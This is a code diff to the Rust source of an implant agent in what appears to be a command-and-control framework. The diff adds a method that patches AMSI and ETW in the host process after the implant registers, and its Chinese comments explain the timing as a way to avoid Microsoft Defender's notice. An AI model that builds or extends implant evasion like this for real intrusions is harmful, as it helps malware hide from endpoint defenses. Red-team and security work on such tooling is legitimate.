@@ -4,7 +4,7 @@ use red_cell_common::crypto::{
     AgentCryptoMaterial, derive_session_keys, derive_session_keys_for_version,
     generate_agent_crypto_material,
 };
-use tracing::info;
+use tracing::{info, warn};
 
 use std::collections::HashMap;
 
@@ -13,8 +13,9 @@ use crate::metadata::{
     os_service_pack, process_ppid, process_tid, username,
 };
 
+use crate::bypass::BypassEngine;
 use crate::coffeeldr::{self, BofOutputQueue};
-use crate::config::SpecterConfig;
+use crate::config::{AmsiEtwMode, SpecterConfig};
 use crate::dispatch::{MemFileStore, PsScriptStore};
 use crate::download::DownloadTracker;
 use crate::ecdh::EcdhSession;
@@ -140,6 +141,32 @@ impl SpecterAgent {
             screen_error_streak: 0,
             ecdh_session: None,
         })
+    }
+
+    /// 注册成功后按配置应用 AMSI / ETW 绕过。
+    ///
+    /// 时机与 Archon 对齐：先完成首次注册，再改宿主进程的 `AmsiScanBuffer` /
+    /// `NtTraceEvent`。启动即加载 `amsi.dll` 更容易被 Defender 注意到。
+    /// 补丁失败只记录警告，不中断主循环——绕过是增强项，不该让植入体失联。
+    fn apply_amsi_etw_bypass(&self) {
+        match self.config.amsi_etw_mode {
+            // 操作员显式关闭，或 profile 没配：不动宿主进程。
+            AmsiEtwMode::None => {}
+            AmsiEtwMode::Patch => {
+                // BypassEngine 只保存“原始字节”用于将来 restore；drop 本身不会
+                // 撤销补丁，因此进程级补丁在整个 agent 生命周期内持续生效。
+                let mut engine = BypassEngine::new();
+                match engine.apply() {
+                    Ok(count) => info!(count, "AMSI/ETW 内存补丁已应用"),
+                    Err(error) => warn!(%error, "AMSI/ETW 内存补丁失败，agent 继续运行"),
+                }
+            }
+            // Specter 未移植 Archon 的 Dr0 + VEH 硬件断点引擎。teamserver 在
+            // 构建阶段已拒绝 hwbp；这里兜底，防止手工改配置后静默失效。
+            AmsiEtwMode::Hwbp => {
+                warn!("AMSI/ETW 硬件断点模式未实现，本次不应用补丁");
+            }
+        }
     }
 
     /// Collect metadata about the current host environment.
